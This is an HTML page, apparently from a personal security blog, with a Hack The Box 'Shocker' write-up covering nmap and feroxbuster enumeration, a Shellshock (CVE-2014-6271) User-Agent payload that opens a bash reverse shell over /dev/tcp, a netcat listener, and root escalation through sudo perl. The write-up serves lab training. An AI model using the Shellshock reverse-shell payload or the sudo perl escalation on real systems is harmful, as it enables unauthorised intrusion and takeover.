@@ -1,0 +1,477 @@
+<!DOCTYPE html>
+<html class="dark" lang="en">
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+    <meta charset="utf-8"/>
+    <meta content="width=device-width, initial-scale=1.0" name="viewport"/>
+    <title>Shocker | figueron</title>
+    
+    <script src="https://cdn.tailwindcss.com?plugins=forms,container-queries,typography"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;400;500;600;700&amp;display=swap" rel="stylesheet"/>
+    <link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet"/>
+    
+    <script>
+        tailwind.config = {
+            darkMode: "class",
+            theme: {
+                extend: {
+                    colors: {
+                        "primary": "#22c55e",
+                        "primary-dim": "#15803d",
+                        "background-dark": "#000000",
+                        "surface": "#050505",
+                        "surface-highlight": "#0a0a0a",
+                        "border-subtle": "#262626",
+                        "text-muted": "#a3a3a3",
+                        "text-dim": "#525252",
+                    },
+                    fontFamily: { "display": ["Space Grotesk", "sans-serif"] },
+                },
+            },
+        }
+    </script>
+
+    <style>
+        body { background-color: #000000; color: #ffffff; }
+        .scanline { width: 100%; height: 1px; z-index: 10; background: rgba(255, 255, 255, 0.02); position: absolute; pointer-events: none; }
+        .terminal-glow { box-shadow: 0 0 15px rgba(255, 255, 255, 0.03); }
+        .custom-scrollbar::-webkit-scrollbar {
+            width: 4px;
+        }
+        .custom-scrollbar::-webkit-scrollbar-track {
+            background: #000000;
+        }
+        .custom-scrollbar::-webkit-scrollbar-thumb {
+            background: #333;
+            border-radius: 2px;
+        }
+        .custom-scrollbar::-webkit-scrollbar-thumb:hover {
+            background: #555;
+        }
+    </style>
+</head>
+
+<body class="bg-background-dark min-h-screen flex flex-col font-display selection:bg-white/20 selection:text-white">
+
+    <header class="border-b border-solid border-border-subtle bg-background-dark px-6 py-3 sticky top-0 z-50">
+    <div class="max-w-[1440px] mx-auto flex items-center justify-between">
+        <div class="flex items-center gap-8">
+            <a href="/" class="flex items-center gap-3 text-white group">
+                <div class="size-6 flex items-center justify-center text-primary group-hover:animate-pulse">
+                    <span class="material-symbols-outlined">terminal</span>
+                </div>
+                <h2 class="text-lg font-bold leading-tight tracking-tight uppercase">figueron:~/</h2>
+            </a>
+
+            <nav class="hidden md:flex items-center gap-6">
+                
+                <a class="text-sm font-medium transition-colors text-text-muted hover:text-white" 
+                   href="/posts/">/posts</a>
+
+                <a class="text-sm font-medium transition-colors text-text-muted hover:text-white" 
+                   href="/ctf/">/ctf</a>
+
+                <a class="text-sm font-medium transition-colors text-text-muted hover:text-white" 
+                   href="/challenges/">/challenges</a>
+
+                <a class="text-sm font-medium transition-colors text-white border-b-2 border-white" 
+                   href="/machines/">/machines</a>
+
+            </nav>
+        </div>
+
+        <div class="flex items-center gap-6">
+            <div class="hidden lg:flex items-center bg-surface rounded px-3 py-1.5 border border-border-subtle">
+                <span class="material-symbols-outlined text-text-dim text-sm">search</span>
+                <input class="bg-transparent border-none focus:ring-0 text-sm text-white placeholder:text-text-dim w-48 py-0" placeholder="grep pattern..." type="text"/>
+            </div>
+        </div>
+    </div>
+</header>
+
+
+    <main class="flex-1 flex max-w-[1440px] mx-auto w-full p-6 gap-6 h-[calc(100vh-68px)]">
+        <aside class="w-64 flex flex-col gap-4 shrink-0 hidden md:flex">
+    
+    <div class="bg-surface border border-border-subtle p-4 rounded terminal-glow flex-1 overflow-y-auto custom-scrollbar">
+        
+        <div class="flex flex-col mb-6">
+            <h1 class="text-white text-xs font-bold tracking-[0.2em] uppercase">Directory_Tree</h1>
+            <p class="text-text-dim text-[10px] font-mono">
+                 /mnt/machines 
+            </p>
+        </div>
+
+        <div class="flex flex-col gap-1">
+
+            
+
+                <a href="/machines/" class="flex items-center gap-3 px-3 py-2 rounded bg-white/5 border-l-2 border-white group transition-colors">
+                    <span class="material-symbols-outlined text-primary text-sm group-hover:text-white">lan</span>
+                    <p class="text-white text-sm font-medium">/targets</p>
+                </a>
+
+                <div class="ml-4 flex flex-col gap-1 mt-2">
+                    
+                    <a href="/machines/linux/" class="flex items-center gap-2 px-2 py-1 rounded hover:bg-white/5 group transition-colors">
+                        <span class="material-symbols-outlined text-xs text-primary group-hover:text-primary">terminal</span>
+                        <span class="text-xs font-bold uppercase tracking-wider text-white group-hover:text-white">/linux</span>
+                    </a>
+
+                    <a href="/machines/windows/" class="flex items-center gap-2 px-2 py-1 rounded hover:bg-white/5 group transition-colors">
+                        <span class="material-symbols-outlined text-xs text-text-muted group-hover:text-primary">window</span>
+                        <span class="text-xs font-bold uppercase tracking-wider text-text-muted group-hover:text-white">/windows</span>
+                    </a>
+
+                </div>
+
+            
+
+        </div>
+    </div>
+
+</aside>
+
+
+        
+<div class="flex flex-col gap-6">
+
+    <header class="border-b border-border-subtle pb-6 mb-6">
+        <h1 class="text-3xl font-bold text-white mb-2 font-mono">Shocker</h1>
+        <div class="flex gap-4 text-xs text-text-dim font-mono">
+            <span>2024-09-11</span>
+            <span>Author: rev_figueron</span>
+            <span>Size: 24KB</span>
+        </div>
+    </header>
+
+    <article class="prose prose-invert prose-green max-w-none">
+        <p>
+    <a href="https://app.hackthebox.com/machines/108">
+        <img src="https://labs.hackthebox.com/storage/avatars/efef52a0fb63d9c8db0ab6e50cb6ac79.png" width="500"
+        alt="Descripción">
+    </a>
+</p>
+<h1 id="shocker-writeup">Shocker Writeup</h1>
+<h2 id="table-of-contents">Table of Contents</h2>
+<ol>
+<li><a href="#1-recon">Service Enumeration</a></li>
+<li><a href="#2-web-recon">Web Recon</a></li>
+<li><a href="#3-cve-2014-6271">CVE-2014-6271</a></li>
+<li><a href="#4-privilege-escalation">Privilege Escalation</a></li>
+</ol>
+<h2 id="1-recon">1. Recon</h2>
+<p>As usual, we start with an Nmap scan to identify open ports and services.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ nmap -p- --min-rate <span style="color:#ae81ff">10000</span> -oA scans/nmap-alltcp 10.10.10.56
+</span></span><span style="display:flex;"><span>Starting Nmap 7.91 <span style="color:#f92672">(</span> https://nmap.org <span style="color:#f92672">)</span> at 2021-05-16 06:29 EDT
+</span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#66d9ef">for</span> 10.10.10.56
+</span></span><span style="display:flex;"><span>Host is up <span style="color:#f92672">(</span>0.025s latency<span style="color:#f92672">)</span>.
+</span></span><span style="display:flex;"><span>Not shown: <span style="color:#ae81ff">65533</span> closed ports
+</span></span><span style="display:flex;"><span>PORT     STATE SERVICE
+</span></span><span style="display:flex;"><span>80/tcp   open  http
+</span></span><span style="display:flex;"><span>2222/tcp open  EtherNetIP-1
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Nmap <span style="color:#66d9ef">done</span>: <span style="color:#ae81ff">1</span> IP address <span style="color:#f92672">(</span><span style="color:#ae81ff">1</span> host up<span style="color:#f92672">)</span> scanned in 11.18 seconds
+</span></span><span style="display:flex;"><span>figueron@kali$ nmap -p 80,2222 -sCV -oA scans/nmap-tcpscripts 10.10.10.56
+</span></span><span style="display:flex;"><span>Starting Nmap 7.91 <span style="color:#f92672">(</span> https://nmap.org <span style="color:#f92672">)</span> at 2021-05-16 06:30 EDT
+</span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#66d9ef">for</span> 10.10.10.56
+</span></span><span style="display:flex;"><span>Host is up <span style="color:#f92672">(</span>0.018s latency<span style="color:#f92672">)</span>.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>80/tcp   open  http    Apache httpd 2.4.18 <span style="color:#f92672">((</span>Ubuntu<span style="color:#f92672">))</span>
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.18 <span style="color:#f92672">(</span>Ubuntu<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn<span style="color:#960050;background-color:#1e0010">&#39;</span>t have a title <span style="color:#f92672">(</span>text/html<span style="color:#f92672">)</span>.
+</span></span><span style="display:flex;"><span>2222/tcp open  ssh     OpenSSH 7.2p2 Ubuntu 4ubuntu2.2 <span style="color:#f92672">(</span>Ubuntu Linux; protocol 2.0<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>| ssh-hostkey: 
+</span></span><span style="display:flex;"><span>|   <span style="color:#ae81ff">2048</span> c4:f8:ad:e8:f8:04:77:de:cf:15:0d:63:0a:18:7e:49 <span style="color:#f92672">(</span>RSA<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>|   <span style="color:#ae81ff">256</span> 22:8f:b1:97:bf:0f:17:08:fc:7e:2c:8f:e9:77:3a:48 <span style="color:#f92672">(</span>ECDSA<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>|_  <span style="color:#ae81ff">256</span> e6:ac:27:a3:b5:a9:f1:12:3c:34:a5:5d:5b:eb:3d:e9 <span style="color:#f92672">(</span>ED25519<span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+</span></span><span style="display:flex;"><span>Nmap <span style="color:#66d9ef">done</span>: <span style="color:#ae81ff">1</span> IP address <span style="color:#f92672">(</span><span style="color:#ae81ff">1</span> host up<span style="color:#f92672">)</span> scanned in 7.35 seconds
+</span></span></code></pre></div><p>When visiting the website, we see a simple page with spider telling &ldquo;Don&rsquo;t bug me!&rdquo;.</p>
+<p align="left">
+    <img src="/assets/img/writeupImgs/Shocker/image-20210516063155550.webp"
+    alt="Website">
+</p>    
+<h2 id="2-web-recon">2. Web Recon</h2>
+<p>As we dont see anything interesting on the website, we can run a feroxbuster scan to find hidden directories.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ feroxbuster -u http://10.10.10.56 -f -n
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span> ___  ___  __   __     __      __         __   ___
+</span></span><span style="display:flex;"><span>|__  |__  |__<span style="color:#f92672">)</span> |__<span style="color:#f92672">)</span> | /  <span style="color:#e6db74">`</span>    /  <span style="color:#ae81ff">\ \_</span>/ | |  <span style="color:#ae81ff">\ </span>|__
+</span></span><span style="display:flex;"><span>|    |___ |  <span style="color:#ae81ff">\ </span>|  <span style="color:#ae81ff">\ </span>| <span style="color:#ae81ff">\_</span>_,    <span style="color:#ae81ff">\_</span>_/ / <span style="color:#ae81ff">\ </span>| |__/ |___
+</span></span><span style="display:flex;"><span>by Ben <span style="color:#e6db74">&#34;epi&#34;</span> Risher 🤓                 ver: 2.2.1
+</span></span><span style="display:flex;"><span>───────────────────────────┬──────────────────────
+</span></span><span style="display:flex;"><span> 🎯  Target Url            │ http://10.10.10.56
+</span></span><span style="display:flex;"><span> 🚀  Threads               │ <span style="color:#ae81ff">50</span>
+</span></span><span style="display:flex;"><span> 📖  Wordlist              │ /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt
+</span></span><span style="display:flex;"><span> 👌  Status Codes          │ <span style="color:#f92672">[</span>200, 204, 301, 302, 307, 308, 401, 403, 405<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span> 💥  Timeout <span style="color:#f92672">(</span>secs<span style="color:#f92672">)</span>        │ <span style="color:#ae81ff">7</span>
+</span></span><span style="display:flex;"><span> 🦡  User-Agent            │ feroxbuster/2.2.1
+</span></span><span style="display:flex;"><span> 💉  Config File           │ /etc/feroxbuster/ferox-config.toml
+</span></span><span style="display:flex;"><span> 🪓  Add Slash             │ true
+</span></span><span style="display:flex;"><span> 🚫  Do Not Recurse        │ true
+</span></span><span style="display:flex;"><span> 🎉  New Version Available │ https://github.com/epi052/feroxbuster/releases/latest
+</span></span><span style="display:flex;"><span>───────────────────────────┴──────────────────────
+</span></span><span style="display:flex;"><span> 🏁  Press <span style="color:#f92672">[</span>ENTER<span style="color:#f92672">]</span> to use the Scan Cancel Menu™
+</span></span><span style="display:flex;"><span>──────────────────────────────────────────────────
+</span></span><span style="display:flex;"><span><span style="color:#ae81ff">403</span>       11l       32w      294c http://10.10.10.56/cgi-bin/
+</span></span><span style="display:flex;"><span><span style="color:#ae81ff">403</span>       11l       32w      292c http://10.10.10.56/icons/
+</span></span><span style="display:flex;"><span><span style="color:#ae81ff">403</span>       11l       32w      300c http://10.10.10.56/server-status/
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span><span style="color:#75715e">####################] - 15s    29999/29999   0s      found:3       errors:0      </span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span><span style="color:#75715e">####################] - 14s    29999/29999   2039/s  http://10.10.10.56</span>
+</span></span></code></pre></div><p>This was the execution that showed more info, with flags <code>-f</code> to append / to each request&rsquo;s URL, this means that there would be more paths inside this matches and <code>-n</code> to not recurse.</p>
+<p>Next, we do this for every match we found.</p>
+<p>For the <code>/cgi-bin/</code> directory, we can try for .sh, .cgi and .pl files, because they are common in this kind of directories. Cgi-bin is a directory used to execute scripts on the server side.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ feroxbuster -u http://10.10.10.56/cgi-bin/ -x sh,cgi,pl
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span> ___  ___  __   __     __      __         __   ___
+</span></span><span style="display:flex;"><span>|__  |__  |__<span style="color:#f92672">)</span> |__<span style="color:#f92672">)</span> | /  <span style="color:#e6db74">`</span>    /  <span style="color:#ae81ff">\ \_</span>/ | |  <span style="color:#ae81ff">\ </span>|__
+</span></span><span style="display:flex;"><span>|    |___ |  <span style="color:#ae81ff">\ </span>|  <span style="color:#ae81ff">\ </span>| <span style="color:#ae81ff">\_</span>_,    <span style="color:#ae81ff">\_</span>_/ / <span style="color:#ae81ff">\ </span>| |__/ |___
+</span></span><span style="display:flex;"><span>by Ben <span style="color:#e6db74">&#34;epi&#34;</span> Risher 🤓                 ver: 2.2.1
+</span></span><span style="display:flex;"><span>───────────────────────────┬──────────────────────
+</span></span><span style="display:flex;"><span> 🎯  Target Url            │ http://10.10.10.56/cgi-bin/
+</span></span><span style="display:flex;"><span> 🚀  Threads               │ <span style="color:#ae81ff">50</span>
+</span></span><span style="display:flex;"><span> 📖  Wordlist              │ /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt
+</span></span><span style="display:flex;"><span> 👌  Status Codes          │ <span style="color:#f92672">[</span>200, 204, 301, 302, 307, 308, 401, 403, 405<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span> 💥  Timeout <span style="color:#f92672">(</span>secs<span style="color:#f92672">)</span>        │ <span style="color:#ae81ff">7</span>
+</span></span><span style="display:flex;"><span> 🦡  User-Agent            │ feroxbuster/2.2.1
+</span></span><span style="display:flex;"><span> 💉  Config File           │ /etc/feroxbuster/ferox-config.toml
+</span></span><span style="display:flex;"><span> 💲  Extensions            │ <span style="color:#f92672">[</span>sh, cgi, pl<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span> 🔃  Recursion Depth       │ <span style="color:#ae81ff">4</span>
+</span></span><span style="display:flex;"><span> 🎉  New Version Available │ https://github.com/epi052/feroxbuster/releases/latest
+</span></span><span style="display:flex;"><span>───────────────────────────┴──────────────────────
+</span></span><span style="display:flex;"><span> 🏁  Press <span style="color:#f92672">[</span>ENTER<span style="color:#f92672">]</span> to use the Scan Cancel Menu™
+</span></span><span style="display:flex;"><span>──────────────────────────────────────────────────
+</span></span><span style="display:flex;"><span><span style="color:#ae81ff">200</span>        7l       17w        0c http://10.10.10.56/cgi-bin/user.sh
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span><span style="color:#75715e">####################] - 57s   359988/359988  0s      found:1       errors:0      </span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span><span style="color:#75715e">####################] - 57s   119996/119996  2089/s  http://10.10.10.56/cgi-bin/</span>
+</span></span></code></pre></div><p>We found a user.sh file, let&rsquo;s see what it contains.</p>
+<p align="center">
+    <img src="/assets/img/writeupImgs/Shocker/image-20210516070515215.webp"
+    alt="User.sh">
+</p>
+<p>Going to the website with burp and capturing the request, we can see that the user.sh file is being executed and in this case this is the command <code>uptime</code>.</p>
+<p>This would be an example of <code>uptime</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ uptime
+</span></span><span style="display:flex;"><span> 07:08:38 up <span style="color:#ae81ff">5</span> days, 16:27, <span style="color:#ae81ff">35</span> users,  load average: 0.00, 0.08, 0.18
+</span></span></code></pre></div><h2 id="3-cve-2014-6271">3. CVE-2014-6271</h2>
+<p>After a bit of researching, I found this <a href="https://pentesterlab.com/exercises/cve-2014-6271">interesting CVE</a>.</p>
+<!-- markdownlint-capture -->
+<!-- markdownlint-disable -->
+<blockquote>
+<p><strong>info</strong>: &ldquo;This vulnerability impacts the Bourne Again Shell (Bash). Bash is not usually available through a web application but can be indirectly exposed through a Common Gateway Interface (CGI).&rdquo;
+{: .prompt-info }</p>
+</blockquote>
+<!-- markdownlint-restore -->
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ curl -H <span style="color:#e6db74">&#34;User-Agent: () { :;}; /bin/bash -i &gt;&amp; /dev/tcp/&lt;ip&gt;/&lt;port&gt; 0&gt;&amp;1&#34;</span>
+</span></span></code></pre></div><p>Now, we just listen to that port on the attacker machine and we will get a shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ nc -lvnp &lt;port&gt;
+</span></span></code></pre></div><h1 id="4-privilege-escalation">4. Privilege Escalation</h1>
+<p>After getting a shell, we can see that we are the user <code>shelly</code>. So we can run <code>sudo -l</code> to see what we can run as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>shelly@Shocker:/home/shelly$ sudo -l
+</span></span><span style="display:flex;"><span>Matching Defaults entries <span style="color:#66d9ef">for</span> shelly on Shocker:
+</span></span><span style="display:flex;"><span>    env_reset, mail_badpass,
+</span></span><span style="display:flex;"><span>    secure_path<span style="color:#f92672">=</span>/usr/local/sbin<span style="color:#ae81ff">\:</span>/usr/local/bin<span style="color:#ae81ff">\:</span>/usr/sbin<span style="color:#ae81ff">\:</span>/usr/bin<span style="color:#ae81ff">\:</span>/sbin<span style="color:#ae81ff">\:</span>/bin<span style="color:#ae81ff">\:</span>/snap/bin
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>User shelly may run the following commands on Shocker:
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">(</span>root<span style="color:#f92672">)</span> NOPASSWD: /usr/bin/perl
+</span></span></code></pre></div><p>We can run perl as root, so we can use this to get a root shell.</p>
+<!-- markdownlint-capture -->
+<!-- markdownlint-disable -->
+<blockquote>
+<p><strong>TIP</strong>: <a href="https://gtfobins.github.io/#">GTFOBins</a> is a nice place to look for when there is a common binary that can be used to escalate privileges, this page contains lots of ways to exploit binaries.
+{: .prompt-tip }</p>
+</blockquote>
+<!-- markdownlint-restore -->
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>shelly@Shocker:/home/shelly$ sudo perl -e <span style="color:#e6db74">&#39;exec &#34;/bin/sh&#34;;&#39;</span>
+</span></span></code></pre></div><p>Now we can read the root flag.</p>
+<p>Done !!</p>
+
+    </article>
+
+</div>
+
+
+        <aside class="w-72 flex flex-col gap-4 shrink-0 hidden lg:flex">
+    
+    <div class="bg-surface border border-border-subtle p-5 rounded terminal-glow">
+        <h3 class="text-white text-xs font-bold tracking-[0.2em] uppercase mb-4 border-b border-border-subtle pb-2">System_Status</h3>
+        <div class="flex flex-col gap-6">
+            <div class="flex flex-col gap-2">
+                <div class="flex justify-between text-[10px]">
+                    <span class="text-text-muted">POSTS_PUBLISHED</span>
+                    <span class="text-white">23</span>
+                </div>
+            </div>
+            
+            <div class="flex flex-col gap-3 p-3 bg-black rounded border border-border-subtle">
+                <span class="text-[10px] text-text-muted font-bold">LATEST_BREACH</span>
+                <p class="text-xs text-white leading-relaxed line-clamp-2">Cloudy Core</p>
+                <a class="text-[10px] text-white hover:underline font-bold" href="http://localhost:1313/challenges/rev/cloudycore/">READ_LOG &gt;</a>
+            </div>
+            
+        </div>
+    </div>
+
+	
+    <div class="border border-border-subtle rounded bg-surface p-4">
+        <div class="mb-3 border-b border-border-subtle pb-2 flex justify-between items-center">
+            <h3 class="text-xs font-bold uppercase tracking-widest text-white">./contents_tree</h3>
+            <span class="text-[10px] text-primary animate-pulse">RDY</span>
+        </div>
+        
+        <nav id="TableOfContents" 
+						 class="font-mono text-[11px] text-text-muted overflow-y-auto max-h-[60vh] custom-scrollbar 
+										[&_a]:block [&_a]:transition-colors [&_a:hover]:text-[#22c55e] [&_a:hover]:font-bold">
+						<nav id="TableOfContents">
+  <ul>
+    <li><a href="#table-of-contents">Table of Contents</a></li>
+    <li><a href="#1-recon">1. Recon</a></li>
+    <li><a href="#2-web-recon">2. Web Recon</a></li>
+    <li><a href="#3-cve-2014-6271">3. CVE-2014-6271</a></li>
+  </ul>
+</nav>
+				</nav>
+    </div>
+    
+
+
+    <div class="bg-surface border border-border-subtle p-5 rounded flex-1">
+        <h3 class="text-white text-xs font-bold tracking-[0.2em] uppercase mb-4 border-b border-border-subtle pb-2">
+            Target_Tags
+        </h3>	
+        
+        <div class="flex flex-wrap gap-2 font-mono">
+            
+            <a href="/tags/cve-2014-6271" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve 2014-6271</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-51467" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve 2023-51467</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-202242092" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2022–42092</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-32629" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2023-32629</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-38646" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2023-38646</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-2023-4220" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2023-4220</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/cve-20249264" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#cve-2024–9264</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/easy" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#easy</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[2]</span>
+            </a>
+            
+            <a href="/tags/heap" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#heap</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/medium" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#medium</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/polkit" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#polkit</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/rev" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#rev</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[3]</span>
+            </a>
+            
+            <a href="/tags/xss" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#xss</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[2]</span>
+            </a>
+            
+        </div>
+        
+    </div>
+
+
+
+
+
+</aside>
+
+    </main>
+
+    <footer class="mt-auto border-t border-border-subtle py-3 px-6 bg-background-dark text-[10px] text-text-dim flex justify-between items-center">
+    <div class="flex gap-4">
+        <span>UPTIME: </span>
+    </div>
+    <div class="flex items-center gap-1">
+        <span class="size-2 bg-primary rounded-full animate-pulse"></span>
+        <span>SYSTEM_NOMINAL</span>
+    </div>
+</footer>
+
+
+    <div class="scanline top-0 left-0"></div>
+    </body>
+</html>
